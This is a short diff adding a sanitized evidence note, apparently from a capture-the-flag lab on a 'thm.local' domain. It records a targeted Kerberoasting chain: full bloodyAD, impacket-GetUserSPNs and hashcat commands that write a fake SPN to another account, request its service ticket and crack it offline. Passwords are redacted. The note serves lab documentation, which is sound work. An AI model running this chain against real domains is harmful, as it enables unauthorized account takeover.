@@ -1,0 +1,20 @@
+[Sanitized Evidence] SPN Modification and Targeted Kerberoasting
+
+Commands:
+bloodyAD -u ZACHARY_HUNT -p '[REDACTED]' -d thm.local --host 10.49.161.11 set object JERRI_LANCASTER servicePrincipalName -v 'http/fake.thm.local'
+
+impacket-GetUserSPNs thm.local/ZACHARY_HUNT:'[REDACTED]' -dc-ip 10.49.161.11 -request-user JERRI_LANCASTER
+
+hashcat -m 13100 jerry.txt /usr/share/wordlists/rockyou.txt
+
+Result:
+An SPN was written to JERRI_LANCASTER, a service ticket was requested, and the
+resulting TGS was successfully cracked offline.
+
+Recovered password:
+[REDACTED]
+
+Sensitive material removed:
+- Source account plaintext password
+- JERRI_LANCASTER plaintext password
+- Kerberos TGS material
